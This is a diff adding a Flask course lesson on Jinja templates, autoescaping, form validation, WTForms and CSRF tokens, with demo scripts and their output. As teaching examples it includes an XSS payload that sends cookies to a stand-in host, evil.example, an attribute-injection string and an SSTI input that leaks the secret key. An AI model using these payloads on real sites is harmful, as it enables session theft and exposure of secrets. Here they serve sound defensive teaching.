@@ -535,4 +535,208 @@ def extend(id):
   cheat: ["`@app.get(\"/tools/<int:id>\")`: rule → endpoint (name of the function) → function.","Converters: `string` (default), `int`, `float`, `path`, `uuid`, `any(a,b)`. Does not fit: 404. Wrong method: 405.","Winner: fixed text > `int` > `string` > `path`, whatever the order in the file.","Rule `/x/`: `/x` gives 308. Rule `/x`: `/x/` gives 404. Decide once.","`url_for(\"loans.show\", id=4, tab=\"photos\")`; same blueprint: `url_for(\".show\", …)`; mail: `_external=True`.","Own converter: `regex`, `to_python`, `to_url`, `weight`; `app.url_map.converters[\"code\"] = …`. No database in it.","`bp = Blueprint(\"loans\", __name__, url_prefix=\"/loans\")` … `app.register_blueprint(bp)`.","`@bp.before_request` protects an area. Route decorator on top, `@login_required` below it."],
 }),
 /* == end flask-routing-blueprints == */
+/* == flask-templates-forms == */
+'flask-templates-forms': lesson({
+  min: 33,
+  learn: ["Say when Jinja escapes and when it does not","Build pages from a base template, blocks, includes and macros","Validate a form on the server and show it again with its errors","Use WTForms without treating it as magic","Explain CSRF and stop it with a token","Use the pattern Post, Redirect, Get with a flash message"],
+  met: ["Input", "Operation", "Result"],
+  boxes: [["tpl","Template","doc","HTML with gaps"],["esc","Autoescape","shield","text stays text"],["form","The form","filter","check, then store"],["csrf","CSRF token","lock","did our page send this?"]],
+  extra: {"mem":{"k":"chips","x":500,"y":300,"w":800,"l":"TRACE","c":[]}},
+  steps: [
+    { tag: "SETUP", n: "A strange tool", h: "What does a tool called <script> do?", 
+      p: ["In the first version of the tool library the pages were strings: `return f\"<h1>{tool.name}</h1>\"`. Then somebody registered a tool with the name `<script>fetch('//evil.example?c=' + document.cookie)</script>`. The f-string put it into the page, and every visitor’s browser ran it. This is **cross-site scripting**, XSS. The browser cannot know which part of the page came from you and which from a stranger.",
+          "A second visitor sent the form without a name, and a third typed “five euros” as the deposit. Both ended in an error 500. And a teacher asks what happens if a foreign page contains a form that points to your address. So this lesson has three subjects: **templates**, which keep text and markup apart, **forms**, which check everything on the server, and the **CSRF token**, which proves that your own page sent the form."],
+      c: ["key","Everything a visitor sends is text. It must not become markup, not reach the database unchecked, and not come from a foreign page."], on: ["tpl"], o: {"mem":{"l":"A strange tool","c":["tool name <script>…</script>","f\"<h1>{name}</h1>\"","the code runs in every visitor’s browser"],"hl":[2]}},
+      f: [["tpl","mem","good","f\"<h1>{name}</h1>\""]], note: "return render_template(\"tools/show.html\", tool=tool)", m: ["tool name <script>…</script>","f\"<h1>{name}</h1>\"","the code runs in every visitor’s browser"] },
+    { tag: "CONCEPT", n: "The template", h: "What does Jinja add to HTML?", 
+      p: ["A template is an HTML file with gaps. `{{ tool.name }}` prints a value, `{% if %}` and `{% for %}` decide and repeat, `{# … #}` is a comment. `render_template(\"tools/show.html\", tool=tool)` fills it. A dot looks for an attribute first and then for a key, so `tool.name` works for objects and dicts. Filters stand behind a bar: `{{ price|round(2) }}`. In a loop there is `loop.index`, `loop.last`, and an `else` branch for the empty list.",
+          "Some names are always there: `request`, `session`, `g`, `config`, `url_for` and `get_flashed_messages`. You add your own with `@app.context_processor`. A missing variable prints nothing at all, which hides typing errors: `{{ tol.name }}` raises an error, but `{{ titel }}` is simply empty. So set `app.jinja_env.undefined = StrictUndefined`, and each unknown name fails. Calculate in the view and not in the template; there the logic can neither be tested nor found."],
+      c: ["key","`{{ value }}`, `{% statement %}`, `value|filter`. With `StrictUndefined` typing errors are loud."], on: ["tpl"], o: {"mem":{"l":"The template","c":["{{ titel }} with a typing error","the default prints nothing","with StrictUndefined: UndefinedError"],"hl":[2]}},
+      f: [["tpl","mem","good","the default prints nothing"]], note: "app.jinja_env.undefined = jinja2.StrictUndefined", m: ["{{ titel }} with a typing error","the default prints nothing","with StrictUndefined: UndefinedError"] },
+    { tag: "THEORY", n: "Autoescape", h: "Why is the script harmless now?", 
+      p: ["In a template `{{ tool.name }}` does not write the text as it is. The characters `<`, `>`, `&`, `\"` and `'` become `&lt;`, `&gt;` and so on. The browser shows them, but no longer reads them as markup. This happens for every value, so nobody can forget it. If a value *is* markup, it has the type `Markup`, a kind of string that says “I am already safe”. Jinja leaves it alone, and whatever you add to it with `+` or `%` is escaped.",
+          "Now the limits. Flask switches escaping on by the **end of the file name**: `.html`, `.htm`, `.xml`, `.xhtml`, `.svg`, and for `render_template_string`. A file called `mail.html.j2` is **not** escaped. Pure Jinja without Flask escapes nothing at all unless you ask for it. And `|safe` or `Markup(value)` switches the protection off for that value, so it must never touch anything that comes from a visitor. For formatted comments use a cleaner such as `nh3`."],
+      c: ["key","Escaped by the end of the file name. `|safe` means: I vouch for this text."], on: ["esc"], o: {"mem":{"l":"Autoescape","c":["<b> in {{ x }} of a.html, and of a.html.j2","escaped, not escaped","&lt;b&gt; and <b>"],"hl":[2]}},
+      f: [["esc","mem","good","escaped, not escaped"]], note: "Markup(\"<b>%s</b>\") % name   # the name is escaped, the b is not", m: ["<b> in {{ x }} of a.html, and of a.html.j2","escaped, not escaped","&lt;b&gt; and <b>"] },
+    { tag: "PROBLEM", n: "Where escaping ends", h: "Which gaps are still dangerous?", 
+      p: ["Escaping is made for text between tags and for attributes **in quotes**. Without quotes it fails: `<a title={{ name }}>` with the name `x onclick=evil()` contains no character that has to be escaped, and still there is a new attribute. Always write `title=\"{{ name }}\"`. A link is another case: `<a href=\"{{ url }}\">` with `javascript:alert(1)` is correct HTML and runs code at the click. There you have to check that the address begins with `https://`.",
+          "In a `<script>` other rules hold. For data use the filter `tojson`: `const tool = {{ tool|tojson }};`. It writes valid JSON and replaces `<` by `\\u003c`, so that nobody can close the script tag. The worst mistake is a template that contains input itself: `render_template_string(\"Hello \" + name)`. Then `{{ config }}` as a name prints your secret key, and with some skill commands run on the server. This is **SSTI**, template injection. Input is always a *value*, never part of the template."],
+      c: ["warn","Quotes around attributes, `tojson` in scripts, check links, and never build a template from input."], bad: ["esc"], o: {"mem":{"l":"Where escaping ends","c":["name = {{ config.SECRET_KEY }}","render_template_string(\"Hello \" + name)","the page shows your secret key"],"hl":[2]}},
+      f: [["esc","mem","bad","render_template_string(\"Hello \" + name)"]], note: "render_template_string(\"Hello {{ name }}\", name=name)", m: ["name = {{ config.SECRET_KEY }}","render_template_string(\"Hello \" + name)","the page shows your secret key"] },
+    { tag: "CONCEPT", n: "One frame", h: "How do 30 pages get the same menu?", 
+      p: ["`base.html` holds the frame: head, menu, foot. The places that change are **blocks**: `{% block body %}{% endblock %}`. A page begins with `{% extends \"base.html\" %}` and fills only the blocks. What stands outside of a block in a child template is thrown away without a message, a popular cause of “my text does not appear”. With `{{ super() }}` you add to the content of the parent and do not replace it, for example in the title.",
+          "For smaller pieces there are two tools. `{% include \"tools/_card.html\" %}` inserts a file, and it sees all the variables of the place where it stands. A **macro** is a function: `{% macro field(name, label) %}`. It gets its arguments and does not see the variables around it, so it can be reused without surprises. You import it with `{% from \"_forms.html\" import field %}`. Rule of thumb: a frame by `extends`, a piece of a page by `include`, something with parameters by a macro."],
+      c: ["key","`extends` + `block` for the frame, `include` for pieces, `macro` for parameters."], on: ["tpl"], o: {"mem":{"l":"One frame","c":["{% block title %}Drill · {{ super() }}{% endblock %}","the parent’s title is “Library”","Drill · Library"],"hl":[2]}},
+      f: [["tpl","mem","good","the parent’s title is “Library”"]], note: "{% extends \"base.html\" %}{% block body %}…{% endblock %}", m: ["{% block title %}Drill · {{ super() }}{% endblock %}","the parent’s title is “Library”","Drill · Library"] },
+    { tag: "CONCEPT", n: "Reading the form", h: "What arrives in `request.form`?", 
+      p: ["The browser sends the fields as text, and `request.form` is a dict with a special feature: a name may occur several times. `form[\"tool\"]` gives the first value, `form.getlist(\"day\")` all. If the key is missing, `form[\"tool\"]` ends in a 400, which is right for a field that your page always sends. `form.get(\"days\", type=int)` converts, and gives None if that fails. A checkbox that is not ticked is **not sent at all**, so you test `\"insured\" in request.form`.",
+          "The `required` and `max=\"14\"` in the HTML help honest visitors; whoever uses `curl` never sees them. So everything has to be checked again on the server: is it there, does it have the right type, is it allowed, does it belong to this person? Files are found in `request.files`. Set `MAX_CONTENT_LENGTH`, or else somebody sends 10 GB. Since Flask 3.1 the other form fields are limited to 500,000 bytes in memory by `MAX_FORM_MEMORY_SIZE`."],
+      c: ["key","Everything is text, may be missing or occur twice. Checks in the browser are comfort, those on the server are the rule."], on: ["form"], o: {"mem":{"l":"Reading the form","c":["days=five","form.get(\"days\", type=int)","None, no exception"],"hl":[2]}},
+      f: [["form","mem","good","form.get(\"days\", type=int)"]], note: "days = request.form.get(\"days\", type=int)", m: ["days=five","form.get(\"days\", type=int)","None, no exception"] },
+    { tag: "SOLUTION", n: "Show it again", h: "What do you do with a wrong form?", 
+      p: ["The view for a form has three ways out. GET: show an empty form. POST with mistakes: show the **same** form again, with what was typed and a message at each field, status 422 or 400. Nothing is more annoying than a form that is empty after one mistake. POST and all is well: store, and then **redirect**. The answer to a successful POST is never a page, or else a reload sends the form once more, and there are two drills.",
+          "This is called *Post, Redirect, Get*. Give the redirect the status 303, which means “now fetch this with GET”. Because it is a new request, the message “Drill added” has to survive in between: `flash(\"Drill added\")` puts it into the session, and `get_flashed_messages()` in the base template takes it out, exactly once. The redirect protects against F5, but not against an impatient double click; that is prevented by a unique key in the database."],
+      c: ["key","Mistakes: the form again, with the input and messages. Success: store, `flash`, `redirect(…, 303)`."], on: ["form"], o: {"mem":{"l":"Show it again","c":["POST ok, then F5","the browser repeats only the GET","one drill, not two"],"hl":[2]}},
+      f: [["form","mem","good","the browser repeats only the GET"]], note: "flash(\"Drill added\"); return redirect(url_for(\"tools.show\", id=tool.id), 303)", m: ["POST ok, then F5","the browser repeats only the GET","one drill, not two"] },
+    { tag: "CONCEPT", n: "WTForms", h: "What does the library take off your hands?", 
+      p: ["With five fields the checking code gets long. **WTForms** describes a form as a class: each field has a type, a label and a list of validators. `form.validate()` converts and checks everything and collects the messages in `form.errors`. After a mistake `{{ form.name }}` writes the field again with the old input. **Flask-WTF** joins this with Flask: `FlaskForm` reads `request.form` by itself, `validate_on_submit()` means “it is a POST and everything is right”, and the CSRF token is included.",
+          "A rule of your own is a method `validate_<field>`, or a function that raises `ValidationError`. Four points to know. `DataRequired` refuses the number 0; for numbers take `InputRequired`. `Optional` ends the chain when the field is empty. `form.populate_obj(tool)` writes all the fields into an object, so the class must not contain a field that the visitor may not change. And WTForms is for HTML forms; for JSON a Pydantic model is the better choice."],
+      c: ["key","Fields + validators → `validate_on_submit()` → `form.errors` or clean values in `form.<field>.data`."], on: ["form"], o: {"mem":{"l":"WTForms","c":["deposit = 0 with DataRequired","0 counts as empty","error; InputRequired accepts it"],"hl":[2]}},
+      f: [["form","mem","good","0 counts as empty"]], note: "if form.validate_on_submit(): …", m: ["deposit = 0 with DataRequired","0 counts as empty","error; InputRequired accepts it"] },
+    { tag: "PROBLEM", n: "CSRF", h: "Who has sent this form?", 
+      p: ["Mia is logged in to the library. In another tab she opens a page with a competition. It contains an invisible form: `<form action=\"https://tools.example/account/delete\" method=\"post\">`, and a script submits it. The browser sends the request to your server, and **attaches Mia’s cookie**, since that is what it always does. For your app it looks like Mia. This is *cross-site request forgery*. The attacker never sees the answer, but does not need it: the account is gone.",
+          "The first defence is an attribute of the cookie. With `SameSite=Lax` the browser sends it from foreign pages only with ordinary links, not with a POST. Chrome behaves like this even if nothing is said, other browsers do not, so set `SESSION_COOKIE_SAMESITE=\"Lax\"`; in Flask the default is None. This does not help if a GET changes something, `/logout` or `/tools/7/delete`. And a subdomain such as `blog.tools.example` counts as the *same site*, so a hole there is enough."],
+      c: ["warn","The browser attaches cookies by itself. A cookie proves who, but not that your page sent the request. GET must never change anything."], bad: ["csrf"], o: {"mem":{"l":"CSRF","c":["foreign page submits a POST","the browser attaches the session cookie","your app sees a genuine Mia"],"hl":[2]}},
+      f: [["csrf","mem","bad","the browser attaches the session cookie"]], note: "app.config[\"SESSION_COOKIE_SAMESITE\"] = \"Lax\"", m: ["foreign page submits a POST","the browser attaches the session cookie","your app sees a genuine Mia"] },
+    { tag: "SOLUTION", n: "The token", h: "How does the server recognise its own form?", 
+      p: ["The server puts a random value into the session, and the same value into each form as a hidden field. A foreign page can send a form, but it cannot **read** your page, so it does not know the value. At a POST the server compares both, with `hmac.compare_digest`, and refuses with 400 if they differ. With Flask-WTF it is one line, `CSRFProtect(app)`: then every POST, PUT, PATCH and DELETE is checked, also those without a FlaskForm. In the form stands `{{ csrf_token() }}`.",
+          "JavaScript sends the token in the header `X-CSRFToken`. For an API that takes a token in the header `Authorization` and no cookies the check is superfluous, for no browser attaches this header by itself; there you write `csrf.exempt(api)`. Current browsers also send `Sec-Fetch-Site`, which says `cross-site` for foreign pages, and some frameworks check only that. In tests one switches it off, `WTF_CSRF_ENABLED = False`, and keeps one test with it switched on."],
+      c: ["key","A secret in the session and in the form. A foreign page can send, but not read."], on: ["csrf"], o: {"mem":{"l":"The token","c":["foreign form without the token","session has \"k3…\", the form has nothing","400 Bad Request"],"hl":[2]}},
+      f: [["csrf","mem","good","session has \"k3…\", the form has nothing"]], note: "<input type=\"hidden\" name=\"csrf_token\" value=\"{{ csrf_token() }}\">", m: ["foreign form without the token","session has \"k3…\", the form has nothing","400 Bad Request"] },
+    { tag: "TRADE-OFF", n: "Templates or JavaScript", h: "Do you still render on the server today?", 
+      p: ["A page from a template arrives complete, works without JavaScript, and needs no API and no second project. For forms, lists and an admin area this is less work than React with an API behind it. If single parts are to change without a new page, **HTMX** fits: a button fetches a piece of HTML, `hx-post=\"/tools/7/loan\"`, and your view returns the small template `_card.html` that you already have for `include`. The server decides everything, as before.",
+          "A frontend of its own pays off when the page behaves like a program: moving things around, working offline, or when a phone app needs the same API anyway. Then Flask returns JSON, and the next lesson is about that. Both can live side by side in one app. Speed is seldom the reason: Jinja compiles templates to Python code and keeps them, so filling a page takes well under a millisecond in most cases. What takes time are the queries that a template starts by `loan.member.name` in a loop."],
+      c: ["key","Forms and lists: templates, perhaps with HTMX. A page like a program: an API and JavaScript."], on: ["tpl"], o: {"mem":{"l":"Templates or JavaScript","c":["50 loans, {{ loan.member.name }} in the loop","one query per row","51 queries, the template is not to blame"],"hl":[2]}},
+      f: [["tpl","mem","good","one query per row"]], note: "return render_template(\"tools/_card.html\", tool=tool)   # for HTMX", m: ["50 loans, {{ loan.member.name }} in the loop","one query per row","51 queries, the template is not to blame"] },
+    { tag: "INTERVIEW", n: "Three attacks", h: "How do you tell XSS, SSTI and CSRF apart?", 
+      p: ["Ask each time: whose computer runs what? With **XSS** the browser of a *visitor* runs foreign script code, because your page contained input as markup. The remedy is escaping, and in addition a header `Content-Security-Policy` that forbids scripts written into the page. With **SSTI** *your server* carries out input, because it became part of a template. The remedy is to pass values. With **CSRF** no foreign code runs on your side at all: a foreign page only makes the browser send a genuine request. The remedy is the token.",
+          "Interviewers like the follow-up: *does the token help against XSS?* No, the other way round: a script that runs inside your page can read the token and send any form. So one XSS hole makes the CSRF protection worthless. *Does HttpOnly help?* It keeps scripts from reading the session cookie, but the script can still send requests from the page itself. *Does HTTPS help?* Against listening in, yes, against none of these three. Whoever can explain this order has understood the subject."],
+      c: ["key","XSS: the visitor’s browser. SSTI: your server. CSRF: a genuine request with a foreign will behind it."], on: ["esc"], o: {"mem":{"l":"Three attacks","c":["an XSS hole on the page","the script reads the hidden token","the CSRF check lets it through"],"hl":[2]}},
+      f: [["esc","mem","good","the script reads the hidden token"]], note: "Content-Security-Policy: script-src 'self'", m: ["an XSS hole on the page","the script reads the hidden token","the CSRF check lets it through"] },
+    { tag: "RECAP", n: "The rules", h: "What do you take along?", 
+      p: ["Text goes into templates as a value, and Jinja escapes it, if the file ends with `.html`. Quotes around attributes, `tojson` in scripts, no `|safe` for foreign text, no template made from input. Pages inherit from a base, pieces are included, macros take parameters. A form is checked on the server, shown again with its mistakes, and after success comes a redirect. A CSRF token protects everything that changes something and relies on a cookie.",
+          "The tool `<script>` now stands in the list as a harmless line of text. Whoever forgets the deposit gets the form back with a message, and the page with the competition gets a 400. The volunteers like the site so much that somebody wants to write an app for the phone. It needs no HTML, but data: tools as JSON, errors that a program can read, and an address that does not change next month. How Flask becomes a good API is the subject of the next lesson."],
+      c: ["key","Escape, check, redirect, token."], on: ["form"], o: {"mem":{"l":"The rules","c":["<script> as a name, empty deposit, foreign form","escape, validate, compare token","text, message, 400"],"hl":[2]}},
+      f: [["form","mem","good","escape, validate, compare token"]], note: "validate → store → flash → redirect 303", m: ["<script> as a name, empty deposit, foreign form","escape, validate, compare token","text, message, 400"] },
+  ],
+  code: { title: 'PYTHON', name: "escaping.py", lib: "Flask 3.1", src: `from flask import Flask, render_template, render_template_string as from_text
+from jinja2 import DictLoader, StrictUndefined, UndefinedError
+from markupsafe import Markup
+
+app = Flask("tools", static_folder=None)
+app.secret_key = "s3cret"
+app.jinja_loader = DictLoader({
+    "base.html": "<title>{% block title %}Library{% endblock %}</title>{% block body %}{% endblock %}",
+    "show.html": """{% extends "base.html" %}{% from "_forms.html" import field %}
+{%- block title %}{{ tool }} · {{ super() }}{% endblock %} (this text is lost)
+{%- block body %}<h1>{{ tool }}</h1>{{ field("deposit", 5) }}{% endblock %}""",
+    "_forms.html": '{% macro field(name, value) %}<input name="{{ name }}" value="{{ value }}">{% endmacro %}',
+    "mail.html.j2": "Hello {{ tool }}"})
+evil = "<script>steal()</script>"
+
+with app.test_request_context():
+    print(render_template("show.html", tool=evil))
+    print("other file name:", render_template("mail.html.j2", tool=evil))
+    print("Markup:         ", Markup("<b>%s</b>") % evil)
+    print("no quotes:      ", from_text("<a title={{ x }}>", x="a onclick=evil()"))
+    print("in a script:    ", from_text("const t = {{ x|tojson }};", x={"name": evil}))
+    name = "{{ config.SECRET_KEY }}"
+    print("input as value: ", from_text("Hello {{ name }}", name=name))
+    print("input as code:  ", from_text("Hello " + name))
+    print("typing error:   ", repr(from_text("{{ titel }}")))
+    app.jinja_env.undefined = StrictUndefined
+    try: from_text("{{ titel }} ")
+    except UndefinedError as why: print("strict:          UndefinedError:", why)`, out: `<title>&lt;script&gt;steal()&lt;/script&gt; · Library</title><h1>&lt;script&gt;steal()&lt;/script&gt;</h1><input name="deposit" value="5">
+other file name: Hello <script>steal()</script>
+Markup:          <b>&lt;script&gt;steal()&lt;/script&gt;</b>
+no quotes:       <a title=a onclick=evil()>
+in a script:     const t = {"name": "\\u003cscript\\u003esteal()\\u003c/script\\u003e"};
+input as value:  Hello {{ config.SECRET_KEY }}
+input as code:   Hello s3cret
+typing error:    ''
+strict:          UndefinedError: 'titel' is undefined
+` },
+  codes: [{ title: 'PYTHON', name: "forms.py", lib: "Flask 3.1", src: `import hmac, re, secrets
+from flask import Flask, abort, flash, get_flashed_messages, redirect, render_template_string, request, session, url_for
+
+app = Flask("tools")
+app.config.update(SECRET_KEY="dev", SESSION_COOKIE_SAMESITE="Lax")
+tools = {}
+
+@app.template_global()
+def csrf_token():                                     # what Flask-WTF does for you
+    return session.setdefault("csrf", secrets.token_urlsafe(16))
+
+@app.before_request
+def check_token():
+    if request.method in {"POST", "PUT", "PATCH", "DELETE"}:
+        sent = request.form.get("csrf_token", "") or request.headers.get("X-CSRFToken", "")
+        if not hmac.compare_digest(sent.encode(), session.get("csrf", secrets.token_hex()).encode()): abort(400)
+
+def check(form):
+    """Clean values and one message per field."""
+    values, errors = {"name": form.get("name", "").strip(), "insured": "insured" in form}, {}
+    if not values["name"]: errors["name"] = "Please give the tool a name."
+    values["deposit"] = form.get("deposit", type=int)
+    if values["deposit"] is None: errors["deposit"] = "Please enter whole euros."
+    elif not 0 <= values["deposit"] <= 200: errors["deposit"] = "Between 0 and 200."
+    return values, errors
+
+PAGE = """<form method="post"><input type="hidden" name="csrf_token" value="{{ csrf_token() }}">
+{% for f in ("name", "deposit") %}<input name="{{ f }}" value="{{ typed[f] }}">{% if f in errors %}<em>{{ errors[f] }}</em>{% endif %}
+{% endfor %}</form>"""
+
+@app.route("/tools/new", methods=["GET", "POST"])
+def new():
+    errors = {}
+    if request.method == "POST":
+        values, errors = check(request.form)
+        if not errors:
+            tools[id := len(tools) + 1] = values
+            flash(f"{values['name']} added")
+            return redirect(url_for("show", id=id), 303)
+    return render_template_string(PAGE, typed=request.form, errors=errors), 422 if errors else 200
+
+@app.get("/tools/<int:id>")
+def show(id): return f"{tools[id]} {get_flashed_messages()}"
+
+mia = app.test_client()                               # has a cookie of its own, like a browser
+token = re.search('value="([^"]+)"', mia.get("/tools/new").text)[1]
+
+answer = mia.post("/tools/new", data={"csrf_token": token, "name": 'Drill "Max"', "deposit": "five"})
+print(answer.status_code, *[line for line in answer.text.splitlines() if "deposit" in line or "Max" in line], sep="\\n  ")
+answer = mia.post("/tools/new", data={"csrf_token": token, "name": 'Drill "Max"', "deposit": "5"})
+print(answer.status_code, answer.location)
+print("  ", mia.get(answer.location).text)
+print("   reload:", mia.get(answer.location).text)
+print("foreign page:", mia.post("/tools/new", data={"name": "x", "deposit": "5"}).status_code, "tools:", len(tools))`, out: `422
+  <input name="name" value="Drill &#34;Max&#34;">
+  <input name="deposit" value="five"><em>Please enter whole euros.</em>
+303 /tools/1
+   {'name': 'Drill "Max"', 'insured': False, 'deposit': 5} ['Drill "Max" added']
+   reload: {'name': 'Drill "Max"', 'insured': False, 'deposit': 5} []
+foreign page: 400 tools: 1
+` }, { title: 'PYTHON', name: "with_wtforms.py", norun: true, src: `# forms.py: the same with Flask-WTF 1.3 and WTForms 3.3 (not run here)
+from flask_wtf import CSRFProtect, FlaskForm
+from wtforms import BooleanField, IntegerField, StringField
+from wtforms.validators import InputRequired, Length, NumberRange, ValidationError
+
+csrf = CSRFProtect()                                  # csrf.init_app(app) in the factory
+
+class ToolForm(FlaskForm):
+    name = StringField("Name", validators=[InputRequired(), Length(max=80)])
+    deposit = IntegerField("Deposit", validators=[InputRequired(), NumberRange(0, 200)])
+    insured = BooleanField("Insured")
+
+    def validate_name(self, field):                   # found by its name
+        if name_exists(field.data): raise ValidationError("There is already a tool with this name.")
+
+@bp.route("/new", methods=["GET", "POST"])
+def new():
+    form = ToolForm()
+    if form.validate_on_submit():                     # POST, token right, all fields right
+        tool = service.add(form.name.data, form.deposit.data, form.insured.data)
+        flash(f"{tool.name} added")
+        return redirect(url_for(".show", id=tool.id), 303)
+    return render_template("tools/new.html", form=form), 422 if form.errors else 200
+
+# templates/tools/new.html
+# {% extends "base.html" %}{% from "_forms.html" import row %}
+# {% block body %}<form method="post">{{ form.hidden_tag() }}{{ row(form.name) }}{{ row(form.deposit) }}…</form>{% endblock %}
+# templates/_forms.html
+# {% macro row(field) %}{{ field.label }} {{ field }} {% for e in field.errors %}<em>{{ e }}</em>{% endfor %}{% endmacro %}` }],
+  quiz: [["In which template is {{ name }} NOT escaped by Flask?",["show.html","mail.html.j2","logo.svg"],1,"The end of the file name decides, and .j2 is not in the list."],["What do you send after a successful POST?",["The finished page","A redirect with status 303","204"],1,"Then a reload repeats only the GET."],["Why does a hidden token stop CSRF?",["A foreign page can send a form, but cannot read yours","It encrypts the form","Cookies are switched off"],0,"The value is unknown to the attacker."]],
+  cheat: ["`{{ value }}` is escaped in `.html`, `.htm`, `.xml`, `.xhtml`, `.svg`; not in `.txt` and `.j2`. `|safe` only for your own text.","Attributes in quotes; data in scripts with `|tojson`; check links; never build a template from input.","`{% extends %}` + `{% block %}` + `{{ super() }}`; `{% include %}` sees everything; a macro only its arguments.","`request.form.get(\"days\", type=int)`: None if it does not fit. Unticked checkbox: key is missing.","Mistake: same form with input and messages, 422. Success: `flash`, `redirect(url_for(…), 303)`.","WTForms: `validate_on_submit()`, `form.x.data`, `form.errors`; numbers with `InputRequired`.","CSRF: `CSRFProtect(app)`, `{{ csrf_token() }}`, header `X-CSRFToken`, cookie `SameSite=Lax`.","GET never changes anything. APIs with a header token need no CSRF check."],
+}),
+/* == end flask-templates-forms == */
 };
